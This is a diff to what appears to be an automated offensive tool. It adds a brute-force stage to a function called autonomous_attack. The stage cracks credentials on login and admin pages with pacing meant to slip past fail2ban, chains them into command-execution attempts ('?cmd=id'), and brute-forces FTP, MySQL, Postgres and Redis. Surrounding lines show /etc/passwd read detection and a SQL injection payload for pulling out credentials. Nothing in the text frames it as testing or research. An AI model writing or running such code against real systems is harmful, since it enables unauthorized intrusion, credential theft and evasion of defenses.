@@ -22,6 +22,7 @@ import base64
 import json
 import os
 import re
+import socket
 import sys
 import time
 import urllib.parse
@@ -416,7 +417,57 @@ async def autonomous_attack(target: str, port: int) -> dict:
                 elif 'root:' in body and '/bin/' in body:
                     log(f'📁 File read via {param} on {path}', '93')
 
-    # 3g: SQLi for credential extraction
+    # 3g: Smart brute force on discovered services (avoids fail2ban)
+    log('Smart brute force (fail2ban safe)...', '96')
+    try:
+        from tools.red.smart_brute import SmartBrute
+        bruter = SmartBrute(target, port, delay=0.3, max_attempts=200)
+
+        # HTTP brute on any login/admin pages
+        login_paths = [p for p in live if any(w in p.lower() for w in ['login', 'admin', 'auth'])]
+        for lpath in login_paths[:3]:
+            http_result = await bruter.attack_http(lpath)
+            if http_result.success:
+                log(f'🔑 HTTP creds: {http_result.username}:{http_result.password} on {lpath}', '92')
+                # Try to chain with RCE
+                for cmd_url in [f'{lpath}?cmd=id', f'{lpath}?action=admin&cmd=id']:
+                    st, body, rce = await fetch(target, port, cmd_url)
+                    if rce:
+                        log(f'🔥 Brute → RCE! {cmd_url}', '91')
+                        save_learned_models()
+                        result.update({'success': True, 'chain': f'brute({http_result.username}) -> {cmd_url}',
+                                      'duration': time.time() - start})
+                        return result
+
+        # Service brute (FTP, MySQL, Redis, Postgres) on non-HTTP ports
+        # Probe common service ports
+        svc_ports = [(21, 'ftp'), (3306, 'mysql'), (5432, 'postgres'), (6379, 'redis')]
+        for svc_port, svc_name in svc_ports:
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(2)
+                sock.connect((target, svc_port))
+                sock.close()
+                log(f'  Service {svc_name}:{svc_port} open — brute forcing...', '93')
+                svc_bruter = SmartBrute(target, svc_port, delay=0.3, max_attempts=100)
+                if svc_name == 'ftp':
+                    svc_result = await svc_bruter.attack_ftp()
+                elif svc_name == 'mysql':
+                    svc_result = await svc_bruter.attack_mysql()
+                elif svc_name == 'redis':
+                    svc_result = await svc_bruter.attack_redis()
+                elif svc_name == 'postgres':
+                    svc_result = await svc_bruter.attack_postgres()
+                else:
+                    continue
+                if svc_result.success:
+                    log(f'🔑 {svc_name} creds: {svc_result.username}:{svc_result.password}', '92')
+            except:
+                pass
+    except Exception as e:
+        log(f'  Brute force error: {str(e)[:50]}', '90')
+
+    # 3h: SQLi for credential extraction
     for path in live:
         for param in ['q', 'search', 'id', 'user', 'query']:
             payload = "' OR '1'='1"
